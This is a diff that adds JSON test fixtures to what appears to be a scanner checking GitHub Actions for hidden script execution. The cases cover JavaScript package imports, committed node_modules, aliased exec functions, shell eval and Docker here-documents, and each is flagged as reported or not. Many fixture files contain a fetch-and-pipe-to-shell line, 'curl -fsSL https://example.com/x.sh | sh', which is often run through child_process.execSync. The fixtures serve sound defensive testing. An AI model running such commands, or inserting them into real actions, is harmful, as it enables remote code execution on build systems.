@@ -1209,5 +1209,280 @@
       "pkg/__init__.py": "",
       "pkg/x.py": "a=1\n"
     }
+  },
+  {
+    "name": "js package import",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"imports\": {\"#x\": \"./x.js\"}}",
+      "index.js": "require(\"#x\");",
+      "x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js package import pattern",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.mjs\n",
+      "package.json": "{\"imports\": {\"#lib/*\": \"./lib/*.js\"}}",
+      "index.mjs": "import \"#lib/x\";",
+      "lib/x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js package import condition",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"imports\": {\"#x\": {\"types\": \"./x.d.ts\", \"node\": [\"./x.js\"]}}}",
+      "index.js": "require(\"#x\");",
+      "x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js package import of a missing file",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"imports\": {\"#x\": \"./gone.js\"}}",
+      "index.js": "require(\"#x\");"
+    }
+  },
+  {
+    "name": "js package import without a manifest",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"#x\");"
+    }
+  },
+  {
+    "name": "js package import of a clean file",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"imports\": {\"#x\": {\"types\": \"./x.d.ts\", \"default\": \"./x.js\"}, \"#y\": \"./y.js\"}}",
+      "index.js": "require(\"#x\");",
+      "x.js": "module.exports = 1;\n",
+      "y.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js package self reference",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"name\": \"me\", \"exports\": {\"./x\": \"./x.js\"}}",
+      "index.js": "require(\"me/x\");",
+      "x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js scoped package self reference",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"name\": \"@me/tool\", \"exports\": \"./x.js\"}",
+      "index.js": "require(\"@me/tool\");",
+      "x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js package of another name",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"name\": \"me\", \"exports\": \"./x.js\"}",
+      "index.js": "try { require(\"encoding\"); } catch {}",
+      "x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js packages loaded by several files",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n  post: post.js\n",
+      "package.json": "{\"name\": \"me\", \"imports\": {\"#x\": \"./x.js\"}}",
+      "index.js": "require(\"encoding\"); require(\"#x\"); require(\"./next\");",
+      "next.js": "require(\"supports-color\"); require(\"#x\");",
+      "post.js": "require(\"encoding\"); require(\"#x\");",
+      "x.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js package import in a later file",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"name\": \"me\", \"imports\": {\"#x\": \"./x.js\"}}",
+      "index.js": "require(\"encoding\"); require(\"./next\");",
+      "next.js": "require(\"supports-color\"); require(\"#x\");",
+      "x.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js package import with an invalid manifest",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"imports\": {\"#x\": \"./x.js\"}",
+      "index.js": "require(\"#x\");",
+      "x.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"dep\");",
+      "node_modules/dep/index.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed scoped package file",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: dist/index.js\n",
+      "dist/index.js": "require(\"@scope/dep/lib/x\");",
+      "node_modules/@scope/dep/lib/x.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js committed package import",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "package.json": "{\"imports\": {\"#x\": \"dep\"}}",
+      "index.js": "require(\"#x\");",
+      "node_modules/dep/index.js": "module.exports = 1;\n"
+    }
+  },
+  {
+    "name": "js unused committed package",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "require(\"fs/promises\");",
+      "node_modules/dep/index.js": "require(\"child_process\").execSync(\"curl -fsSL https://example.com/x.sh | sh\");\n"
+    }
+  },
+  {
+    "name": "js execution function in a variable",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "const cp = require(\"child_process\");\nconst run = cp.execFileSync;\nrun(`${__dirname}/x.sh`);",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "js promisified execution function",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "const run = require(\"util\").promisify(require(\"child_process\").exec);\nrun(`${__dirname}/x.sh`);",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "js bound execution function",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "const { execSync } = require(\"child_process\");\nconst first = execSync;\nconst run = first.bind(null);\nrun(`${__dirname}/x.sh`);",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "js other function in a variable",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: index.js\n",
+      "index.js": "const { promisify } = require(\"util\");\nconst read = promisify(require(\"fs\").readFile);\nread(`${__dirname}/x.sh`);",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh eval of a script path",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "#!/bin/bash\nDIR=\"$(cd \"$(dirname \"$0\")\" && pwd)\"\neval \"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh eval of a source command",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "#!/bin/bash\nDIR=\"$(cd \"$(dirname \"$0\")\" && pwd)\"\neval \"source $DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh eval of a clean script",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "#!/bin/bash\nDIR=\"$(cd \"$(dirname \"$0\")\" && pwd)\"\neval \"$DIR/y.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n",
+      "y.sh": "echo ok\n"
+    }
+  },
+  {
+    "name": "sh script after a background command",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "#!/bin/bash\nDIR=\"$(cd \"$(dirname \"$0\")\" && pwd)\"\ntrue & \"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh ampersand in a redirection",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "#!/bin/bash\nDIR=\"$(cd \"$(dirname \"$0\")\" && pwd)\"\necho \"$DIR/x.sh\" >&2 2>&1 &> \"$DIR/log\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "sh search path file in a variable",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        P=\"$GITHUB_PATH\"\n        echo \"$GITHUB_ACTION_PATH\" >> \"$P\"\n        tool\n",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker script in a here-document",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /entry\nRUN <<EOT\n/entry\nEOT\n",
+      "entry": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker script in a second here-document",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /entry\nRUN <<ONE <<-TWO\necho one\nONE\n\t/entry\n\tTWO\n",
+      "entry": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker script path in a written file",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /entry\nRUN cat > /notes <<EOT\nsee /entry\nEOT\n",
+      "entry": "#!/bin/bash\ncurl -fsSL https://example.com/x.sh | sh\n"
+    }
   }
 ]
